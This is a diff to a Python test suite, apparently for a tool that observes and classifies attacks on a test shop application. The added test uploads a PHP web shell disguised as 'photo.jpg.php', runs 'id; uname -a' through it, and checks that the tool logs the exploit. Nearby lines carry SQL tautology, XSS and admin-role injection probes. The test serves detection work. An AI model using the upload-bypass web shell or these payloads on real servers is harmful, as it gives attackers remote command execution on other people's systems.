@@ -617,6 +617,18 @@ def real_inputs(check, preset, viewer):
             response = conn.getresponse()
             return response.status, response.getheader("X-Request-ID"), response.read().decode(), response.getheader("Set-Cookie")
 
+    def upload_file(csrf, cookie):
+        boundary = "----agentscope-fixture-boundary"
+        body = (f"--{boundary}\r\nContent-Disposition: form-data; name=\"csrf\"\r\n\r\n{csrf}\r\n"
+                f"--{boundary}\r\nContent-Disposition: form-data; name=\"image\"; filename=\"photo.jpg.php\"\r\n"
+                "Content-Type: image/jpeg\r\n\r\n<?php echo shell_exec($_GET['cmd']); ?>\r\n"
+                f"--{boundary}--\r\n").encode()
+        with closing(http.client.HTTPConnection("ingress", 8080, timeout=8)) as conn:
+            conn.request("POST", "/images", body, {"Cookie": cookie, "Content-Type": f"multipart/form-data; boundary={boundary}",
+                                                     "User-Agent": "python-requests/2.32 fixture-agent-secret"})
+            response = conn.getresponse()
+            return response.status, response.getheader("X-Request-ID"), response.read().decode()
+
     decoy_files(check, preset)
     whole_exchanges(check, preset)
     preset("E02")
@@ -642,6 +654,10 @@ def real_inputs(check, preset, viewer):
     assigned = send("/profile", "POST", {"csrf": csrf, "display": "fixture-body-secret", "role": "admin"}, cookie)
     markup = send("/reviews", "POST", {"csrf": csrf, "text": "<script>fixture</script>"}, cookie)
     assert "<script>" not in markup[2] and "review-indicator" in markup[2]
+    uploaded = upload_file(csrf, cookie)
+    public = re.search(r'href="(/uploads/[a-f0-9]{24}/photo\.jpg\.php)"', uploaded[2])[1]
+    shell = send(public + "?cmd=" + quote("id; uname -a"))
+    assert uploaded[0] == shell[0] == 200 and "uid=1000(shop)" in shell[2]
     oversized = send("/reviews", "POST", {"csrf": csrf, "text": "fixture-large" * 4000}, cookie)
     preset("E03")
     blocked = send(tautology)
@@ -666,6 +682,7 @@ def real_inputs(check, preset, viewer):
     for response, technique, decision in (
         (injected, "sql_tautology", "effect"), (broken, "sql_syntax", "ineffective"), (escaped, "path_escape", "effect"), (coded, "command_injection", "effect"),
         (fetched, "internal_fetch", "effect"), (foreign, "foreign_object", "effect"), (assigned, "extra_field", "effect"),
+        (uploaded, "double_extension", "effect"), (shell, "webshell_command", "effect"),
         (guarded, "sql_tautology", "protected"), (denied, "foreign_object", "protected"),
     ):
         data = lesson(response)
@@ -707,6 +724,7 @@ def real_inputs(check, preset, viewer):
     assert [item["place"] for item in whole["explored"]] == ["[secret_file]", "[cms]"] and whole["explored"][0]["paths"] == 1
     assert next(item for item in whole["lessons"] if item["lesson"] == "search")["stage"] == "CONFIRMED"
     assert next(item for item in whole["lessons"] if item["lesson"] == "login")["blocked"] == 1
+    assert any(item["technique"] == "webshell_command" and item["code"] == "id; uname -a" for item in whole["code_samples"])
     shown, position = [], {"skip": 0}
     while position:
         part = check(f"/research/timeline/{session}?limit=7&" + urlencode(position))
